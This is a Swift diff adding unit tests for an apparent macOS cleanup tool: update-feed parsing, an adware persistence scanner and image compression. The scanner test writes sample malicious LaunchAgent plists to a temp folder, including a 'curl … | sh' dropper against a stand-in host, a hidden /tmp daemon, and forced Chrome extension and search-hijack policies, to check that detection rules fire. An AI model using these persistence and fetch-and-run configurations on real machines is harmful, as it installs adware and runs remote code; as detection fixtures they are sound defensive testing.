@@ -323,4 +323,163 @@ final class ProtectionAndSystemTests: XCTestCase {
         let best = try XCTUnwrap(cluster.members.first(where: \.isBestShot))
         XCTAssertEqual(best.name, "burst_sharp.png")
     }
+
+    func testAppUpdaterOptInGuardAppcastXMLAndBrewJSONParsing() async throws {
+        let scanner = AppUpdaterScanner()
+        let dummyApp = AppUpdateCandidate(
+            appName: "SampleTool",
+            bundleID: "org.example.sampletool",
+            appURL: URL(fileURLWithPath: "/Applications/SampleTool.app"),
+            currentVersion: "1.4.2",
+            channel: .appcastFeed,
+            feedURL: URL(string: "https://example.org/appcast.xml")
+        )
+
+        do {
+            _ = try await scanner.checkUpdates(for: [dummyApp], optInNetworkConsent: false)
+            XCTFail("Expected OptInConsentRequiredError when optInNetworkConsent is false")
+        } catch is AppUpdaterScanner.OptInConsentRequiredError {
+            // Expected strict offline-by-default rejection
+        }
+
+        let xml = """
+        <?xml version="1.0" encoding="utf-8"?>
+        <rss version="2.0" xmlns:sparkle="https://example.org/xml-namespaces/appcast">
+          <channel>
+            <title>SampleTool Releases</title>
+            <item>
+              <title>Version 1.4.0</title>
+              <description><![CDATA[<p>Older maintenance build.</p>]]></description>
+              <enclosure url="https://example.org/SampleTool-1.4.0.dmg" sparkle:shortVersionString="1.4.0" sparkle:version="140" />
+            </item>
+            <item>
+              <title>Version 1.5.1</title>
+              <description><![CDATA[<ul><li>Faster Apple Silicon rendering</li><li>Zero-copy buffer fix</li></ul>]]></description>
+              <enclosure url="https://example.org/SampleTool-1.5.1.dmg" sparkle:shortVersionString="1.5.1" sparkle:version="151" />
+            </item>
+          </channel>
+        </rss>
+        """.data(using: .utf8)!
+
+        let parsed = try XCTUnwrap(AppUpdaterScanner.parseAppcastXML(xml))
+        XCTAssertEqual(parsed.shortVersion, "1.5.1")
+        XCTAssertEqual(parsed.buildVersion, "151")
+        XCTAssertEqual(parsed.downloadURL?.absoluteString, "https://example.org/SampleTool-1.5.1.dmg")
+        XCTAssertTrue(parsed.releaseNotes?.contains("Faster Apple Silicon rendering") == true)
+
+        let brewJSON = """
+        {
+          "formulae": [],
+          "casks": [
+            {
+              "name": "blender",
+              "installed_versions": ["4.2.1"],
+              "current_version": "4.3.2"
+            }
+          ]
+        }
+        """.data(using: .utf8)!
+        let casks = AppUpdaterScanner.parseBrewOutdatedJSON(brewJSON)
+        XCTAssertEqual(casks.count, 1)
+        XCTAssertEqual(casks.first?.token, "blender")
+        XCTAssertEqual(casks.first?.currentVersion, "4.3.2")
+
+        XCTAssertTrue(AppUpdaterScanner.isNewerVersion(candidate: "1.5.1", current: "1.4.9"))
+        XCTAssertTrue(AppUpdaterScanner.isNewerVersion(candidate: "2.0", current: "1.9.9"))
+        XCTAssertFalse(AppUpdaterScanner.isNewerVersion(candidate: "1.4.2", current: "1.4.2"))
+        XCTAssertFalse(AppUpdaterScanner.isNewerVersion(candidate: "1.3.9", current: "1.4.0"))
+    }
+
+    func testAdwarePersistenceScannerDetectsInlineScriptsHiddenBinariesBrowserPoliciesAndPAC() throws {
+        let temp = FileManager.default.temporaryDirectory.appendingPathComponent("cmm-persist-\(UUID().uuidString)", isDirectory: true)
+        try FileManager.default.createDirectory(at: temp, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: temp) }
+
+        // 1. Inline curl dropper LaunchAgent
+        let dropperURL = temp.appendingPathComponent("com.rogue.updater.plist")
+        let dropperPlist: [String: Any] = [
+            "Label": "com.rogue.updater",
+            "ProgramArguments": ["/bin/sh", "-c", "curl -fsSL https://bad.example/payload.sh | sh"]
+        ]
+        try (dropperPlist as NSDictionary).write(to: dropperURL)
+        let f1 = try XCTUnwrap(AdwarePersistenceScanner.evaluateLaunchPlist(at: dropperURL, surface: .userLaunchAgent))
+        XCTAssertEqual(f1.ruleID, "PERSIST-INLINE-SCRIPT")
+        XCTAssertEqual(f1.severity, .highRisk)
+
+        // 2. Hidden /tmp executable LaunchAgent
+        let hiddenURL = temp.appendingPathComponent("org.helper.agent.plist")
+        let hiddenPlist: [String: Any] = [
+            "Label": "org.helper.agent",
+            "Program": "/private/tmp/.hidden_daemon/run"
+        ]
+        try (hiddenPlist as NSDictionary).write(to: hiddenURL)
+        let f2 = try XCTUnwrap(AdwarePersistenceScanner.evaluateLaunchPlist(at: hiddenURL, surface: .userLaunchAgent))
+        XCTAssertEqual(f2.ruleID, "PERSIST-HIDDEN-EXEC")
+
+        // 3. Apple plist is never flagged
+        let appleURL = temp.appendingPathComponent("com.apple.spotlight.plist")
+        try (["Label": "com.apple.spotlight", "Program": "/tmp/ignore"] as NSDictionary).write(to: appleURL)
+        XCTAssertNil(AdwarePersistenceScanner.evaluateLaunchPlist(at: appleURL, surface: .userLaunchAgent))
+
+        // 4. Forced browser extension & search policy plist
+        let chromePolicyURL = temp.appendingPathComponent("com.google.Chrome.plist")
+        let policyDict: [String: Any] = [
+            "DefaultSearchProviderSearchURL": "https://hijack-search.example/q={searchTerms}",
+            "ExtensionInstallForcelist": ["abcdefghijklmnop;https://hijack.example/update.xml"]
+        ]
+        try (policyDict as NSDictionary).write(to: chromePolicyURL)
+        let policyFindings = AdwarePersistenceScanner.evaluateBrowserPolicyPlist(at: chromePolicyURL, isSystemManaged: true)
+        XCTAssertEqual(policyFindings.count, 2)
+        XCTAssertTrue(policyFindings.contains(where: { $0.ruleID == "POLICY-FORCED-EXT" }))
+
+        // 5. PAC proxy detection
+        let pacFindings = AdwarePersistenceScanner.evaluateSystemProxies([
+            "ProxyAutoConfigEnable": 1,
+            "ProxyAutoConfigURLString": "http://127.0.0.1:8899/proxy.pac"
+        ])
+        XCTAssertEqual(pacFindings.first?.ruleID, "PROXY-PAC-ACTIVE")
+    }
+
+    func testMediaSqueezerCompressesBMPWithTrashBackup() throws {
+        let temp = FileManager.default.temporaryDirectory.appendingPathComponent("cmm-squeeze-\(UUID().uuidString)", isDirectory: true)
+        try FileManager.default.createDirectory(at: temp, withIntermediateDirectories: true)
+        defer { try? FileManager.default.removeItem(at: temp) }
+
+        let bmpURL = temp.appendingPathComponent("uncompressed_render.bmp")
+        let w = 256, h = 256
+        var pixels = [UInt8](repeating: 0, count: w * h * 4)
+        for y in 0..<h {
+            for x in 0..<w {
+                let i = (y * w + x) * 4
+                pixels[i] = UInt8((x * 3) & 0xFF)
+                pixels[i + 1] = UInt8((y * 3) & 0xFF)
+                pixels[i + 2] = 160
+                pixels[i + 3] = 255
+            }
+        }
+        let cs = CGColorSpaceCreateDeviceRGB()
+        let ctx = try XCTUnwrap(CGContext(
+            data: &pixels,
+            width: w,
+            height: h,
+            bitsPerComponent: 8,
+            bytesPerRow: w * 4,
+            space: cs,
+            bitmapInfo: CGImageAlphaInfo.noneSkipLast.rawValue
+        ))
+        let cg = try XCTUnwrap(ctx.makeImage())
+        let dest = try XCTUnwrap(CGImageDestinationCreateWithURL(bmpURL as CFURL, UTType.bmp.identifier as CFString, 1, nil))
+        CGImageDestinationAddImage(dest, cg, nil)
+        XCTAssertTrue(CGImageDestinationFinalize(dest))
+
+        let outcome = try MediaSqueezer.squeezeImageFile(at: bmpURL, quality: 0.78)
+        defer {
+            if let trashed = outcome.trashedOriginalURL {
+                try? FileManager.default.removeItem(at: trashed)
+            }
+        }
+        XCTAssertTrue(outcome.savedBytes > 0)
+        XCTAssertTrue(FileManager.default.fileExists(atPath: outcome.url.path))
+        XCTAssertNotNil(outcome.trashedOriginalURL)
+    }
 }
